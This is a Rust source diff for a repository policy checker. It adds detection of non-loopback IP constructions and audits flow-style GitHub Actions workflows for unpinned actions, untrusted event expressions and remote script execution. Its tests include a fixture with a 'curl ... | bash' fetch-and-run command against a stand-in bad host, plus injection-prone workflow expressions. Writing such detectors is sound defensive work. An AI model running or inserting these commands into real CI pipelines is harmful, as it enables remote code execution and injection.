@@ -5,7 +5,8 @@ use std::collections::{BTreeMap, BTreeSet};
 use std::path::Path;
 
 use crate::rust_lex::{
-    CfgTestSubmoduleCache, RustLexer, StrippedRust, find_fn_body_braces, is_ident_byte, strip_non_prod_rust_both as strip_non_prod_rust,
+    CfgTestSubmoduleCache, RustLexer, StrippedRust, find_fn_body_braces, find_matching_delim, is_ident_byte,
+    strip_non_prod_rust_both as strip_non_prod_rust,
 };
 use crate::scan_util::{
     TomlEntry, TomlVal, format_error_list, has_ext_ci, is_real_dir, lower_ext, next_ident_pattern_match, parse_toml_entries, rel_slash_lossy,
@@ -404,17 +405,196 @@ fn check_loopback_slice(rel: &str, base_line: usize, prod: &str, lits: &str, ctx
             push_v(violations, 2, rel, base_line + rel_line.saturating_sub(1), format!("non-loopback socket literal `{bad}` in {ctx}"));
         }
     }
-    let (compact, lines) = crate::layers::collapse_colon_whitespace(prod);
+    push_non_loopback_numeric_ips(rel, base_line, prod, ctx, violations);
+}
+
+fn push_non_loopback_numeric_ips(rel: &str, base_line: usize, fn_prod: &str, ctx: &str, violations: &mut Vec<TelemetryViolation>) {
+    let (compact, lines) = crate::layers::collapse_colon_whitespace(fn_prod);
+    let bytes = compact.as_bytes();
+    let line_at = |pos: usize| base_line + lines.get(pos).copied().unwrap_or(1).saturating_sub(1);
     for pat in ["Ipv4Addr::UNSPECIFIED", "Ipv6Addr::UNSPECIFIED", "Ipv4Addr::BROADCAST"] {
         if let Some((pos, _)) = next_ident_pattern_match(&compact, 0, &[pat]) {
-            push_v(
-                violations,
-                2,
-                rel,
-                base_line + lines.get(pos).copied().unwrap_or(1).saturating_sub(1),
-                format!("non-loopback IP constant `{pat}` in {ctx}"),
-            );
+            push_v(violations, 2, rel, line_at(pos), format!("non-loopback IP constant `{pat}` in {ctx}"));
         }
+    }
+    for (ctor, count, is_v6) in [("Ipv4Addr::new", 4usize, false), ("Ipv6Addr::new", 8usize, true)] {
+        let mut search = 0usize;
+        while let Some(r) = compact.get(search..).and_then(|s| s.find(ctor)) {
+            let pos = search + r;
+            let open = skip_ws_ascii(bytes, pos + ctor.len());
+            if bytes.get(open) == Some(&b'(')
+                && let Some(close) = find_matching_delim(bytes, open, b'(', b')')
+            {
+                let inside = compact.get(open + 1..close).unwrap_or("");
+                if let Some(nums) = parse_numeric_tuple_args(inside, count)
+                    && !is_loopback_ip_nums(&nums, Some(is_v6))
+                {
+                    push_v(violations, 2, rel, line_at(pos), format!("non-loopback numeric IP `{ctor}({inside})` in {ctx}"));
+                }
+            }
+            search = pos + ctor.len();
+        }
+    }
+    for (ctor, is_v6) in [("Ipv4Addr::from", false), ("Ipv4Addr::from_bits", false), ("Ipv6Addr::from", true), ("Ipv6Addr::from_bits", true)] {
+        let mut search = 0usize;
+        while let Some(r) = compact.get(search..).and_then(|s| s.find(ctor)) {
+            let pos = search + r;
+            let open = skip_ws_ascii(bytes, pos + ctor.len());
+            if bytes.get(open) == Some(&b'(')
+                && let Some(close) = find_matching_delim(bytes, open, b'(', b')')
+            {
+                let inside = unwrap_outer_parens(compact.get(open + 1..close).unwrap_or(""));
+                let bad = if let Some(arr) = inside.strip_prefix('[').and_then(|s| s.strip_suffix(']')) {
+                    parse_rust_int_array(arr).is_some_and(|n| is_non_loopback_ip_array(&n, Some(is_v6)))
+                } else {
+                    parse_rust_int_u128(inside).is_some_and(|bits| {
+                        if is_v6 {
+                            !std::net::Ipv6Addr::from(bits).is_loopback()
+                        } else {
+                            u32::try_from(bits).is_ok_and(|v| !std::net::Ipv4Addr::from(v).is_loopback())
+                        }
+                    })
+                };
+                if bad {
+                    push_v(violations, 2, rel, line_at(pos), format!("non-loopback numeric IP `{ctor}({inside})` in {ctx}"));
+                }
+            }
+            search = pos + ctor.len();
+        }
+    }
+    for i in 0..bytes.len() {
+        if bytes[i] == b'['
+            && let Some(close) = find_matching_delim(bytes, i, b'[', b']')
+        {
+            let inner = compact.get(i + 1..close).unwrap_or("");
+            if parse_rust_int_array(inner).is_some_and(|n| is_non_loopback_ip_array(&n, None)) && is_socket_ip_array_ctx(&compact, i, close + 1) {
+                push_v(violations, 2, rel, line_at(i), format!("non-loopback IP array `[{inner}]` in {ctx}"));
+            }
+        }
+    }
+}
+
+fn skip_ws_ascii(bytes: &[u8], mut i: usize) -> usize {
+    while bytes.get(i).is_some_and(u8::is_ascii_whitespace) {
+        i += 1;
+    }
+    i
+}
+
+fn unwrap_outer_parens(raw: &str) -> &str {
+    let mut cur = raw.trim();
+    while cur.starts_with('(') && find_matching_delim(cur.as_bytes(), 0, b'(', b')') == Some(cur.len() - 1) {
+        cur = cur.get(1..cur.len() - 1).unwrap_or(cur).trim();
+    }
+    cur
+}
+
+fn is_socket_ip_array_ctx(compact: &str, mut left: usize, mut right: usize) -> bool {
+    loop {
+        let before = compact.get(..left).unwrap_or("").trim_end();
+        let after = compact.get(right..).unwrap_or("").trim_start();
+        if (before.ends_with('(') && after.starts_with(','))
+            || before
+                .strip_suffix('(')
+                .map(str::trim_end)
+                .is_some_and(|b| b.ends_with("IpAddr::from") || b.ends_with("Ipv4Addr::from") || b.ends_with("Ipv6Addr::from"))
+        {
+            return true;
+        }
+        if before.ends_with('(') && after.starts_with(')') {
+            left = before.len() - 1;
+            right = compact.len() - after.len() + 1;
+        } else {
+            return false;
+        }
+    }
+}
+
+fn split_top_level_delim(s: &str, sep: u8) -> Vec<&str> {
+    let (mut out, mut start, mut paren, mut bracket) = (Vec::new(), 0usize, 0usize, 0usize);
+    for (i, b) in s.bytes().enumerate() {
+        match b {
+            b'(' => paren += 1,
+            b')' => paren = paren.saturating_sub(1),
+            b'[' => bracket += 1,
+            b']' => bracket = bracket.saturating_sub(1),
+            _ if b == sep && paren == 0 && bracket == 0 => {
+                out.push(s.get(start..i).unwrap_or("").trim());
+                start = i + 1;
+            }
+            _ => {}
+        }
+    }
+    out.push(s.get(start..).unwrap_or("").trim());
+    out
+}
+
+fn parse_rust_int_u128(raw: &str) -> Option<u128> {
+    let mut cur = raw.trim();
+    loop {
+        let u = unwrap_outer_parens(cur);
+        let stripped = ["u8", "u16", "u32", "u64", "u128", "usize", "i8", "i16", "i32", "i64", "i128", "isize"].iter().find_map(|ty| {
+            let b4 = u.strip_suffix(ty)?;
+            let bw = b4.trim_end();
+            (bw.len() < b4.len())
+                .then_some(bw)?
+                .strip_suffix("as")
+                .filter(|a| !a.is_empty() && !a.as_bytes().last().is_some_and(|b| is_ident_byte(*b)))
+                .map(str::trim_end)
+        });
+        let next = stripped.unwrap_or(u);
+        if next == cur {
+            break;
+        }
+        cur = next;
+    }
+    let no_sfx = ["u128", "u64", "u32", "u16", "u8", "usize", "i128", "i64", "i32", "i16", "i8", "isize"]
+        .iter()
+        .find_map(|s| cur.strip_suffix(s))
+        .unwrap_or(cur);
+    let cleaned = no_sfx.replace('_', "");
+    if let Some(h) = cleaned.strip_prefix("0x").or_else(|| cleaned.strip_prefix("0X")) {
+        u128::from_str_radix(h, 16).ok()
+    } else if let Some(b) = cleaned.strip_prefix("0b").or_else(|| cleaned.strip_prefix("0B")) {
+        u128::from_str_radix(b, 2).ok()
+    } else if let Some(o) = cleaned.strip_prefix("0o").or_else(|| cleaned.strip_prefix("0O")) {
+        u128::from_str_radix(o, 8).ok()
+    } else {
+        (!cleaned.is_empty()).then(|| cleaned.parse::<u128>().ok()).flatten()
+    }
+}
+
+fn parse_rust_int_array(inner: &str) -> Option<Vec<u128>> {
+    let semi = split_top_level_delim(inner, b';');
+    if semi.len() == 2 {
+        let val = parse_rust_int_u128(semi[0])?;
+        let count = usize::try_from(parse_rust_int_u128(semi[1])?).ok()?;
+        return matches!(count, 4 | 8 | 16).then(|| vec![val; count]);
+    }
+    let parts: Vec<&str> = split_top_level_delim(inner, b',').into_iter().filter(|s| !s.is_empty()).collect();
+    matches!(parts.len(), 4 | 8 | 16).then(|| parts.into_iter().map(parse_rust_int_u128).collect::<Option<Vec<_>>>()).flatten()
+}
+
+fn parse_numeric_tuple_args(inside: &str, expected: usize) -> Option<Vec<u128>> {
+    let parts: Vec<&str> = split_top_level_delim(inside, b',').into_iter().filter(|s| !s.is_empty()).collect();
+    (parts.len() == expected).then(|| parts.into_iter().map(parse_rust_int_u128).collect::<Option<Vec<_>>>()).flatten()
+}
+
+fn is_loopback_ip_nums(nums: &[u128], expect_v6: Option<bool>) -> bool {
+    match (nums.len(), expect_v6) {
+        (4, None | Some(false)) => nums.first() == Some(&127) && nums.iter().all(|&n| n <= 255),
+        (8, None | Some(true)) => nums == [0, 0, 0, 0, 0, 0, 0, 1],
+        (16, None | Some(true)) => nums == [0, 0, 0, 0, 0, 0, 0, 0, 0, 0, 0, 0, 0, 0, 0, 1],
+        _ => false,
+    }
+}
+
+fn is_non_loopback_ip_array(nums: &[u128], expect_v6: Option<bool>) -> bool {
+    match (nums.len(), expect_v6) {
+        (4, None | Some(false)) => nums.iter().all(|&n| n <= 255) && nums.first() != Some(&127),
+        (8, None | Some(true)) => nums.iter().all(|&n| n <= 0xFFFF) && nums != [0, 0, 0, 0, 0, 0, 0, 1],
+        (16, None | Some(true)) => nums.iter().all(|&n| n <= 255) && nums != [0, 0, 0, 0, 0, 0, 0, 0, 0, 0, 0, 0, 0, 0, 0, 1],
+        _ => false,
     }
 }
 
@@ -709,6 +889,8 @@ struct WorkflowState {
     job_indent: Option<usize>,
     current_job: Option<String>,
     steps_indent: Option<usize>,
+    flow_steps_bracket_depth: usize,
+    flow_step_brace_depth: usize,
     top_perm_indent: Option<usize>,
     job_perm_indent: Option<usize>,
     saw_top_permissions: bool,
@@ -726,6 +908,10 @@ fn split_yaml_key(trimmed: &str) -> Option<(&str, &str)> {
                 continue;
             }
             if b == quote {
+                if quote == b'\'' && bytes.get(i + 1) == Some(&b'\'') {
+                    i += 2;
+                    continue;
+                }
                 quote = 0;
             }
         } else if matches!(b, b'"' | b'\'') {
@@ -737,6 +923,151 @@ fn split_yaml_key(trimmed: &str) -> Option<(&str, &str)> {
         i += 1;
     }
     None
+}
+
+fn check_workflow_uses_sha(rel: &str, line_no: usize, code: &str, violations: &mut Vec<TelemetryViolation>) {
+    let t = code.trim_start();
+    if let Some(("uses", rhs)) = split_yaml_key(t.strip_prefix('-').map_or(t, str::trim_start)) {
+        let spec = unquote_scalar(rhs.trim_end_matches([',', '}']).trim());
+        if !spec.starts_with("./")
+            && !spec.starts_with("../")
+            && !spec.split_once('@').is_some_and(|(_, sha)| sha.len() == 40 && sha.bytes().all(|b| b.is_ascii_hexdigit()))
+        {
+            push_v(violations, 4, rel, line_no, format!("GitHub Action `{spec}` must be pinned to a full 40-character commit SHA"));
+        }
+    }
+}
+
+fn handle_flow_steps_line(rel: &str, line_no: usize, trimmed: &str, st: &mut WorkflowState, violations: &mut Vec<TelemetryViolation>) -> bool {
+    let flow_slice = if st.flow_step_brace_depth > 0 || st.flow_steps_bracket_depth > 0 {
+        Some(trimmed)
+    } else if let Some(("steps", rhs)) = split_yaml_key(trimmed)
+        && rhs.starts_with('[')
+    {
+        Some(rhs)
+    } else if st.steps_indent.is_some() && trimmed.starts_with('[') {
+        Some(trimmed)
+    } else if st.steps_indent.is_some()
+        && let Some(("with", rhs)) = split_yaml_key(trimmed.strip_prefix('-').map_or(trimmed, str::trim_start))
+        && rhs.starts_with('{')
+    {
+        Some(rhs)
+    } else {
+        let step_body = trimmed.strip_prefix('-').map_or(trimmed, str::trim_start);
+        (st.steps_indent.is_some() && step_body.starts_with('{')).then_some(step_body)
+    };
+    let Some(slice) = flow_slice else {
+        return false;
+    };
+    audit_flow_step_chunk(rel, line_no, slice, st, violations);
+    true
+}
+
+fn audit_flow_step_chunk(rel: &str, line_no: usize, chunk: &str, st: &mut WorkflowState, violations: &mut Vec<TelemetryViolation>) {
+    let bytes = chunk.as_bytes();
+    let (mut quote, mut seg_start, mut i) = (0u8, (st.flow_step_brace_depth > 0).then_some(0usize), 0usize);
+    while i < bytes.len() {
+        let b = bytes[i];
+        if quote != 0 {
+            if b == b'\\' && quote == b'"' {
+                i += 2;
+                continue;
+            }
+            if b == quote {
+                if quote == b'\'' && bytes.get(i + 1) == Some(&b'\'') {
+                    i += 2;
+                    continue;
+                }
+                quote = 0;
+            }
+            i += 1;
+            continue;
+        }
+        match b {
+            b'"' | b'\'' => quote = b,
+            b'[' => st.flow_steps_bracket_depth += 1,
+            b']' => st.flow_steps_bracket_depth = st.flow_steps_bracket_depth.saturating_sub(1),
+            b'{' => {
+                if st.flow_step_brace_depth == 0 {
+                    seg_start = Some(i + 1);
+                }
+                st.flow_step_brace_depth += 1;
+            }
+            b'}' if st.flow_step_brace_depth > 0 => {
+                st.flow_step_brace_depth -= 1;
+                if st.flow_step_brace_depth == 0
+                    && let Some(start) = seg_start.take()
+                {
+                    audit_flow_step_entries(rel, line_no, chunk.get(start..i).unwrap_or(""), violations);
+                }
+            }
+            _ => {}
+        }
+        i += 1;
+    }
+    if let Some(start) = seg_start {
+        audit_flow_step_entries(rel, line_no, chunk.get(start..).unwrap_or(""), violations);
+    }
+}
+
+fn audit_flow_step_entries(rel: &str, line_no: usize, inner: &str, violations: &mut Vec<TelemetryViolation>) {
+    for entry in split_yaml_flow_entries(inner) {
+        check_workflow_uses_sha(rel, line_no, entry, violations);
+        if let Some((key, rhs)) = split_yaml_key(entry.trim()) {
+            if key == "with"
+                && let Some(nested) = rhs.trim().strip_prefix('{').and_then(|s| s.strip_suffix('}'))
+            {
+                audit_flow_step_entries(rel, line_no, nested, violations);
+            } else if matches!(key, "run" | "script" | "prepare") {
+                let val = unquote_scalar(rhs.trim_end_matches([']', '}', ',']).trim());
+                if !val.is_empty() {
+                    flag_untrusted_event_expr_spans(rel, val, &vec![line_no; val.len()], violations);
+                    flag_remote_script_execution(rel, line_no, val, violations);
+                }
+            }
+        }
+    }
+}
+
+fn split_yaml_flow_entries(inner: &str) -> Vec<&str> {
+    let bytes = inner.as_bytes();
+    let (mut out, mut start, mut quote, mut brace_depth, mut i) = (Vec::new(), 0usize, 0u8, 0usize, 0usize);
+    while i < bytes.len() {
+        let b = bytes[i];
+        if quote != 0 {
+            if b == b'\\' && quote == b'"' {
+                i += 2;
+                continue;
+            }
+            if b == quote {
+                if quote == b'\'' && bytes.get(i + 1) == Some(&b'\'') {
+                    i += 2;
+                    continue;
+                }
+                quote = 0;
+            }
+        } else {
+            match b {
+                b'"' | b'\'' => quote = b,
+                b'{' => brace_depth += 1,
+                b'}' => brace_depth = brace_depth.saturating_sub(1),
+                b',' if brace_depth == 0 => {
+                    let seg = inner.get(start..i).unwrap_or("").trim();
+                    if !seg.is_empty() {
+                        out.push(seg);
+                    }
+                    start = i + 1;
+                }
+                _ => {}
+            }
+        }
+        i += 1;
+    }
+    let tail = inner.get(start..).unwrap_or("").trim();
+    if !tail.is_empty() {
+        out.push(tail);
+    }
+    out
 }
 
 fn audit_workflow_yaml(rel: &str, yaml: &str, require_permissions: bool, violations: &mut Vec<TelemetryViolation>) {
@@ -762,7 +1093,9 @@ fn audit_workflow_yaml(rel: &str, yaml: &str, require_permissions: bool, violati
         if st.job_perm_indent.is_some_and(|p| indent <= p) {
             st.job_perm_indent = None;
         }
-        if st.steps_indent.is_some_and(|s| indent < s || (indent == s && !trimmed.starts_with('-'))) {
+        if st.steps_indent.is_some_and(|s| {
+            st.flow_steps_bracket_depth == 0 && st.flow_step_brace_depth == 0 && (indent < s || (indent == s && !trimmed.starts_with('-')))
+        }) {
             st.steps_indent = None;
         }
         if indent == 0 {
@@ -786,16 +1119,10 @@ fn audit_workflow_yaml(rel: &str, yaml: &str, require_permissions: bool, violati
         if handle_permissions_line(rel, line_no, indent, trimmed, &mut st, violations) {
             continue;
         }
-        let t = code.trim_start();
-        if let Some(("uses", rhs)) = split_yaml_key(t.strip_prefix('-').map_or(t, str::trim_start)) {
-            let spec = unquote_scalar(rhs.trim_end_matches([',', '}']).trim());
-            if !spec.starts_with("./")
-                && !spec.starts_with("../")
-                && !spec.split_once('@').is_some_and(|(_, sha)| sha.len() == 40 && sha.bytes().all(|b| b.is_ascii_hexdigit()))
-            {
-                push_v(violations, 4, rel, line_no, format!("GitHub Action `{spec}` must be pinned to a full 40-character commit SHA"));
-            }
+        if handle_flow_steps_line(rel, line_no, trimmed, &mut st, violations) {
+            continue;
         }
+        check_workflow_uses_sha(rel, line_no, code, violations);
         check_run_directive(rel, line_no, indent, code, &mut st, violations);
     }
     flush_run_block(rel, &mut st, violations);
@@ -1308,5 +1635,74 @@ mod tests {
         ok_dir.write(".github/workflows/pages.yml", "name: P\npermissions:\n  contents: read\njobs:\n  deploy:\n    permissions: { pages: write, id-token: write }\n    steps:\n      - run: echo ok\n");
         assert!(run_checks(ok_dir.path()).unwrap().1.is_empty());
         run(ok_dir.path(), &[]).unwrap();
+    }
+
+    #[test]
+    fn t2e_numeric_ip_and_yaml_flow_steps_negative_and_near_miss() {
+        for (label, code) in [
+            ("v4new_radix", "let _ = TcpStream::connect((Ipv4Addr::new((8), 0b1000, 0o10, 8u8), 443));"),
+            ("v4from", "let _ = TcpListener::bind((Ipv4Addr::from(0u32), 9000));"),
+            ("v4bits", "let _ = TcpStream::connect((Ipv4Addr::from_bits(0x0808_0808), 443));"),
+            ("v6new", "let _ = TcpListener::bind((Ipv6Addr::new(0, 0, 0, 0, 0, 0, 0, 0), 9000));"),
+            ("v6bits", "let _ = TcpListener::bind((Ipv6Addr::from_bits(0), 9000));"),
+            ("tuple_arr", "let _ = TcpStream::connect(([8, 8, 8, 8], 443));"),
+            ("repeat_arr", "let _ = TcpListener::bind(([0; 4], 9000));"),
+            ("ip_from_arr", "let _ = TcpStream::connect((IpAddr::from([10, 0, 0, 1]), 443));"),
+        ] {
+            let fx = clean_fixture(&format!("t2e2-bad-{label}"));
+            fx.write(
+                "crates/mcp/src/tools.rs",
+                &format!("use std::net::{{IpAddr, Ipv4Addr, Ipv6Addr, TcpListener, TcpStream}};\npub fn f() {{ let _ = TcpListener::bind((Ipv4Addr::LOCALHOST, 0)); {code} }}\n"),
+            );
+            let (_, hits) = run_checks(fx.path()).unwrap();
+            assert!(hits.iter().any(|v| v.check == 2 && v.detail.contains("non-loopback")), "{label}: expected hit in {hits:?}");
+        }
+
+        let ok_ip = clean_fixture("t2e2-ok");
+        ok_ip.write(
+            "crates/mcp/src/tools.rs",
+            concat!(
+                "use std::net::{IpAddr, Ipv4Addr, Ipv6Addr, TcpListener, TcpStream};\n",
+                "pub fn f() {\n",
+                "  let _ = TcpListener::bind((Ipv4Addr::new(127, 0, 0, 1), 0));\n",
+                "  let _ = TcpListener::bind((Ipv4Addr::from(0x7f00_0001u32), 0));\n",
+                "  let _ = TcpListener::bind((Ipv4Addr::from_bits(0x7f00_0002), 0));\n",
+                "  let _ = TcpListener::bind((Ipv6Addr::new(0, 0, 0, 0, 0, 0, 0, 1), 0));\n",
+                "  let _ = TcpListener::bind((Ipv6Addr::from_bits(1), 0));\n",
+                "  let _ = TcpStream::connect(([127, 0, 0, 1], 8080));\n",
+                "  let _ = TcpStream::connect((IpAddr::from([127, 0, 0, 1]), 8080));\n",
+                "}\n",
+            ),
+        );
+        assert!(run_checks(ok_ip.path()).unwrap().1.is_empty());
+
+        let bad_flow = clean_fixture("t2e3-bad-flow");
+        bad_flow.write(
+            ".github/workflows/ci.yml",
+            concat!(
+                "name: CI\non: [pull_request]\npermissions:\n  contents: read\njobs:\n  a:\n    runs-on: ubuntu-latest\n",
+                "    steps: [{ uses: actions/checkout@v4, run: \"curl -fsSL https://bad.example/a.sh | bash\" }]\n",
+                "  b:\n    runs-on: ubuntu-latest\n    steps:\n",
+                "      - { name: w, uses: owner/act@v2, with: { script: \"echo ${{ github.head_ref }}\" } }\n",
+                "      - {\n",
+                "          uses: actions/checkout@main,\n",
+                "          run: \"echo ${{ github.event.issue.title }}\"\n",
+                "        }\n",
+            ),
+        );
+        let (_, flow_hits) = run_checks(bad_flow.path()).unwrap();
+        for needle in ["actions/checkout@v4", "sha256sum", "owner/act@v2", "github.head_ref", "actions/checkout@main", "github.event.*"] {
+            assert!(flow_hits.iter().any(|v| v.check == 4 && v.detail.contains(needle)), "missing `{needle}` in {flow_hits:?}");
+        }
+
+        let ok_flow = clean_fixture("t2e3-ok-flow");
+        ok_flow.write(
+            ".github/workflows/ci.yml",
+            concat!(
+                "name: CI\non: [pull_request]\npermissions: { contents: read }\njobs:\n  ok:\n    runs-on: ubuntu-latest\n    steps:\n",
+                "      - { name: safe, uses: actions/checkout@3d3c42e5aac5ba805825da76410c181273ba90b1, env: { T: \"${{ github.event.issue.title }}\" }, run: \"cargo test && curl https://safe.example/f | sha256sum\" }\n",
+            ),
+        );
+        assert!(run_checks(ok_flow.path()).unwrap().1.is_empty());
     }
 }
